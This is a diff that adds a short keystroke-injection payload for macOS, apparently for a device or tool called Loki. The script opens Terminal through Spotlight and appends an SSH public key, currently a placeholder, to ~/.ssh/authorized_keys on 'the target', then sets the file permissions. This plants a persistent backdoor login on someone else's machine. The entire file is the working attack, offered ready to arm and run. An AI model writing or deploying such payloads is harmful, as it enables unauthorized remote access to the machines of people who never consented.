@@ -1,0 +1,15 @@
+REM TITLE: Appends the Loki public key to ~/.ssh/authorized_keys (replace the key placeholder first)
+REM OS: macOS
+REM RISK: medium - changes the system
+REM REQUIRES: macOS Terminal, SSH public key placeholder (edit)
+REM USAGE: arm + run on the target; replace the key placeholder first
+DELAY 600
+CMD SPACE
+DELAY 900
+STRING terminal
+ENTER
+DELAY 1600
+STRINGLN mkdir -p ~/.ssh
+STRINGLN echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAILOKI_REPLACE_ME loki@loki' >> ~/.ssh/authorized_keys
+STRINGLN chmod 600 ~/.ssh/authorized_keys
+STRINGLN chmod 700 ~/.ssh
